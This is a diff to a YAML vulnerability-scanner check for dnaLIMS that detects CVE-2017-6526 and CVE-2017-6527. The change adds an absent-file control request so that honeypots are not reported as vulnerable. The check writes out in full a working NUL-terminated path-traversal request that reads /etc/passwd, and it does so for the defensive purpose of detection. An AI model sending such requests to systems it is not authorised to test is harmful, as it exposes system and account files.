@@ -24,7 +24,10 @@
 #      viewAppletFsa.cgi?seqID=<../ x10>etc/passwd%00 sent verbatim with
 #      tcp_connect (reqwest would normalise the path), passwd line required in
 #      the reply. Sent independently of step 1, so each CVE is reported on its
-#      own finding (step-level `cves:`).
+#      own finding (step-level `cves:`). Absent-file control (#2383): after a
+#      hit, seqID=<../ x10>noctis-absent-<random>/etc/passwd%00 is requested
+#      and the finding is raised only when that control gets an HTTP reply
+#      without passwd content (fail closed).
 #
 # Deviations from the NASL (intentional, better coverage):
 #   - Benign arithmetic marker instead of `id` output; no dependency on the
@@ -44,8 +47,11 @@ description: |
   requires the computed sum in the response, which only a real command
   execution can produce. Independently, the seqID parameter of
   /cgi-bin/dna/viewAppletFsa.cgi accepts a NUL-terminated relative path
-  (CVE-2017-6527): the test requests ../../…/etc/passwd%00 and requires a
-  passwd entry in the response. Nothing is written on the target.
+  (CVE-2017-6527): the test requests ../../…/etc/passwd%00 and, when a passwd
+  root entry comes back, sends the same request for an absent file in a
+  random missing directory; the traversal is reported only when that control
+  gets an HTTP reply without passwd content, so a server that answers every
+  path with the same file is not reported. Nothing is written on the target.
 cves: [CVE-2017-6526, CVE-2017-6527]
 cvss: 9.8
 severity: critical
@@ -115,6 +121,21 @@ steps:
     var_name: trav
     var_value: {connected: false, banner: null}
 
+  - id: init-trav-ctrl
+    action: set_var
+    var_name: trav_ctrl
+    var_value: {connected: false, banner: null}
+
+  - id: init-trav-file
+    action: set_var
+    var_name: trav_file
+    var_value: ""
+
+  - id: init-trav-clean
+    action: set_var
+    var_name: trav_clean
+    var_value: false
+
   # NUL-terminated traversal, sent verbatim (no client-side path normalisation).
   - id: traversal
     action: tcp_connect
@@ -122,11 +143,41 @@ steps:
     send: "GET /cgi-bin/dna/viewAppletFsa.cgi?seqID=../../../../../../../../../../etc/passwd%00 HTTP/1.0\r\nHost: {{target_host}}\r\nConnection: close\r\n\r\n"
     store_as: trav
 
+  # No finding here: the reply carries the passwd file. The finding is raised
+  # below once the absent-file control is clean.
   - id: confirm-traversal
     action: match
     source: trav.banner
     pattern: "root:[^:\\r\\n]*:0:0:"
     condition: "type_of(trav.banner) == \"string\""
+    on_match:
+      set_vars:
+        trav_file: "/etc/passwd"
+
+  # ── Control: same traversal, absent file ──
+  # A random missing directory, still ending in etc/passwd, so a honeypot that
+  # keys a fake file on that name answers it too. dnaLIMS answers 404.
+  - id: traversal-control
+    action: tcp_connect
+    port: "{{port}}"
+    condition: 'trav_file != ""'
+    send: "GET /cgi-bin/dna/viewAppletFsa.cgi?seqID=../../../../../../../../../../noctis-absent-{{oob_token}}/etc/passwd%00 HTTP/1.0\r\nHost: {{target_host}}\r\nConnection: close\r\n\r\n"
+    store_as: trav_ctrl
+
+  # Fail closed: the control must have answered over HTTP, without passwd content.
+  - id: traversal-control-verdict
+    action: script
+    condition: 'trav_file != ""'
+    code: |
+      let b = trav_ctrl.banner;
+      type_of(b) == "string" && ereg("^HTTP/1\\.[01] [0-9]{3}", b) && !ereg("root:[^:\\r\\n]*:0:0:", b)
+    store_as: trav_clean
+
+  - id: report-traversal
+    action: match
+    source: trav_file
+    pattern: "^/etc/passwd$"
+    condition: "trav_clean == true"
     on_match:
       finding:
         cves: [CVE-2017-6527]
@@ -135,5 +186,5 @@ steps:
         title: "dnaLIMS viewAppletFsa.cgi Directory Traversal (CVE-2017-6527)"
         confidence_delta: 0.55
         qod: 75
-        evidence: "dnaLIMS viewAppletFsa.cgi returned /etc/passwd content for seqID=../../../../../../../../../../etc/passwd%00 (unauthenticated NUL-terminated traversal)"
+        evidence: "dnaLIMS viewAppletFsa.cgi returned /etc/passwd content for seqID=../../../../../../../../../../etc/passwd%00 (unauthenticated NUL-terminated traversal); the same request for an absent file did not"
         remediation: "Restrict the dnaLIMS web interface to trusted networks and contact dnaTools for a fixed release."
